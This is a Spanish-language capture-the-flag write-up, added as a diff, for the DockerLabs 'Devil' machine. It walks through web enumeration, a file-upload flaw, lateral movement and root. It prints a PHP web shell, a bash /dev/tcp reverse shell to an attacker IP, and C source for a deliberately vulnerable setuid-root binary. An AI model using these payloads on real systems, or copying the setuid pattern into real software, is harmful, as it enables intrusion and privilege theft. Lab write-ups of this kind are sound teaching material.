@@ -1,0 +1,166 @@
+Markdown
+# 😈 DockerLabs: Devil — Write-up
+
+| Plataforma | Sistema Operativo | Categoría | Dificultad |
+| :--- | :--- | :--- | :--- |
+| **DockerLabs** | Linux (Contenedor) | Web / Esteganografía / Escalada | Media |
+
+---
+
+## 📝 Descripción del Reto
+**Devil** es una máquina de DockerLabs muy interesante que juega con la distracción (*rabbit holes*). Aunque el servidor corre **Drupal 10**, expone directorios que simulan un entorno WordPress. La resolución requiere de enumeración web agresiva, descarte de falsos positivos, descifrado de credenciales/pistas ofuscadas, movimiento lateral entre tres usuarios (`www-data` -> `andy` -> `lucas`) y la explotación de un binario con permisos Root basado en un juego interactivo.
+
+---
+
+## 🕵️‍♂️ 1. Reconocimiento y Virtual Hosting
+
+### Comprobación de Conectividad
+Comenzamos verificando la conectividad con la máquina objetivo enviando un único paquete ICMP (*ping*) para confirmar que estuviera activa:
+```bash
+ping -c 1 $IP_OBJETIVO
+Configuración de Virtual Hosting
+Tras detectar que el laboratorio requería resolución de nombres para funcionar correctamente, añadimos el dominio correspondiente al archivo /etc/hosts:
+
+Bash
+echo "$IP_OBJETIVO  devil.lab" >> /etc/hosts
+Escaneo de Puertos e Identificación de Servicios
+Lanzamos un escaneo exhaustivo con nmap para identificar todos los puertos TCP abiertos, analizar las versiones de los servicios y ejecutar los scripts de reconocimiento por defecto:
+
+Bash
+nmap -sS -p- --open -sC -sV -vvv -n -Pn devil.lab
+Resultado del escaneo:
+
+Puerto 80/TCP (HTTP): Servicio HTTP Apache. No se detectaron más puertos abiertos en el sistema.
+
+🌐 2. Fase de Enumeración Web y Callejones sin Salida
+Al ingresar a http://devil.lab/, comenzamos una fase profunda de recolección de información.
+
+Análisis Tecnológico (WhatWeb)
+Interactuamos con whatweb para extraer las tecnologías detrás del sitio, descubriendo que el título era Hackstry y el CMS real correspondía a Drupal:
+
+Bash
+whatweb [http://devil.lab/](http://devil.lab/)
+# Resultado: MetaGenerator[Drupal 10 ([https://www.drupal.org](https://www.drupal.org))], Script[importmap,module], Title[Hackstry]
+Investigación de Vulnerabilidades Públicas (Sin Éxito)
+Con las versiones de Apache y Drupal 10 sobre la mesa, utilizamos searchsploit en nuestra máquina atacante para buscar exploits públicos conocidos:
+
+Bash
+searchsploit drupal 10
+searchsploit apache [version]
+🔍 Nota técnica: Tras revisar los resultados, ningún exploit público era viable o aplicable para el estado de este entorno. Tuvimos que descartar la explotación directa de componentes y continuar con la enumeración de directorios.
+
+Fuzzing de Directorios (Gobuster y Feroxbuster)
+Para descubrir rutas ocultas, inicialmente lanzamos gobuster:
+
+Bash
+gobuster dir -u [http://devil.lab/](http://devil.lab/) -w /usr/share/wordlists/dirb/common.txt -x php,txt,html
+A pesar de que el sitio corría bajo Drupal, gobuster reveló estructuras que simulaban un entorno de WordPress (wp-content). Decidimos realizar un fuzzing mucho más agresivo y dirigido a esa sección utilizando feroxbuster y un diccionario avanzado de SecLists:
+
+Bash
+feroxbuster -u [http://devil.lab/wp-content/](http://devil.lab/wp-content/) -w /usr/share/SecLists/Discovery/Web-Content/directory-list-lowercase-2.3-medium.txt -t 50 -d 10 -x php,php.back,backup,txt,sh,html,js,java,py
+El hallazgo: Dentro de este laberinto de carpetas falsas, localizamos un directorio llamado /backdoor/ que contenía una funcionalidad de subida de archivos sin filtros (Unrestricted File Upload).
+
+💥 3. Acceso Inicial (Explotación Web)
+Subida de la WebShell y Reverse Shell
+Aprovechando el vector en /backdoor/, subimos un script en PHP básico para ejecución de comandos llamado cmd1.php:
+
+PHP
+<?php system($_GET['cmd']); ?>
+Pusimos un listener de netcat en escucha en nuestra máquina en el puerto 4444:
+
+Bash
+nc -nlvp 4444
+Ejecutamos el script apuntando a nuestra IP para forzar una conexión reversa:
+
+Plaintext
+[http://devil.lab/wp-content/backdoor/uploads/cmd1.php?cmd=bash](http://devil.lab/wp-content/backdoor/uploads/cmd1.php?cmd=bash) -c "bash -i >& /dev/tcp/$IP_ATACANTE/4444 0>&1"
+¡Recibimos la conexión con éxito y ganamos acceso como el usuario www-data!
+
+⚔️ 4. Post-Explotación y Movimiento Lateral
+👤 Usuario: www-data
+Una vez dentro del sistema, auditamos los directorios de los usuarios locales. Descubrimos que podíamos listar y atravesar el directorio personal del usuario andy:
+
+Bash
+cd /home/andy
+ls -la
+Descifrando la Pista en Base64
+Inspeccionamos un archivo oculto propiedad de root llamado .pista.txt:
+
+Bash
+cat .pista.txt
+# Output: cm90ODAwMAo=
+Lo decodificamos en nuestra máquina de ataque usando Base64:
+
+Bash
+echo -n "cm90ODAwMAo=" | base64 -d
+# Resultado: rot8000
+El secreto cifrado en /aquilatienes
+Nos movimos al directorio /home/andy/aquilatienes/ (también propiedad de root pero accesible) y leemos password.txt:
+
+Bash
+cat password.txt
+# Output: ç±ªç±·ç±­ç²ç±ç±µç±ªç±µç±¸ç±¬ç±ªç°º
+La cadena de caracteres extraños nos dio bastante lucha. Sin embargo, aplicando la pista anterior (rot8000), logramos descifrar la ofuscación del texto. Con esto en mano, ejecutamos un binario presente en el directorio llamado ftpserver, el cual procesó la información y nos migró exitosamente al usuario lucas.
+
+👤 Usuario: Lucas
+Al listar el directorio personal del usuario lucas, leímos un archivo llamado bonus.txt que nos dejaba la siguiente nota:
+
+"Casi lo logras! Pero antes deberas jugar, encuentra el juego en tu directorio personal."
+
+🚀 5. Escalada de Privilegios (Root)
+Análisis de Binarios SUID (Intentos fallidos)
+Estando como lucas, inicialmente listamos todos los binarios comunes con permisos SUID en el sistema buscando una vía rápida en GTFOBins (como find, env, etc.):
+
+Bash
+find / -perm -4000 -user root -type f 2>/dev/null
+🔍 Nota técnica: Aunque se listaron los binarios SUID habituales, ninguno de ellos tenía una vía de explotación directa que nos permitiera elevar privilegios a Root.
+
+Análisis del Código Fuente (game.c)
+Buscando en el directorio de trabajo de lucas, localizamos un binario ejecutable personalizado llamado EligeOMuere junto a su código fuente en C (game.c). Inspeccionamos el código para entender qué hacía:  
+
+Bash
+cat game.c
+C
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+int main() {
+    int guess;
+    int secret_number = 7; // Número secreto para ganar
+
+    printf("¡Bienvenido al juego de adivinanzas!\n");
+    printf("Adivina el número secreto (entre 1 y 10): ");
+    scanf("%d", &guess);
+
+    if (guess == secret_number) {
+        printf("¡Felicidades! Has adivinado el número.\n");
+        printf("Iniciando shell como root...\n");
+
+        // Cambia el UID efectivo a root (0)
+        setuid(0);
+        system("/bin/bash");
+    } else {
+        printf("Número incorrecto. Intenta de nuevo.\n");
+    }
+
+    return 0;
+}
+El análisis del código reveló que el ejecutable tenía configurado setuid(0) (permisos de Root al ejecutarse) y que si adivinábamos el número secreto (el cual estaba grabado a fuego en el código como el 7), nos otorgaría una consola Bash como administrador.
+
+Ejecución y Root
+Ejecutamos el binario e introdujimos el número mágico:
+
+Plaintext
+/home/lucas/.game$ ./EligeOMuere
+¡Bienvenido al juego de adivinanzas!
+Adivina el número secreto (entre 1 y 10): 7
+¡Felicidades! Has adivinado el número.
+Iniciando shell como root...
+🏁 Evidencia de Compromiso
+Confirmamos nuestra identidad final en el sistema tras ganar la shell del juego:
+
+Bash
+root@devil:/home/lucas/.game# whoami
+root
+¡Máquina Devil completada con éxito tras evadir todos los callejones sin salida!
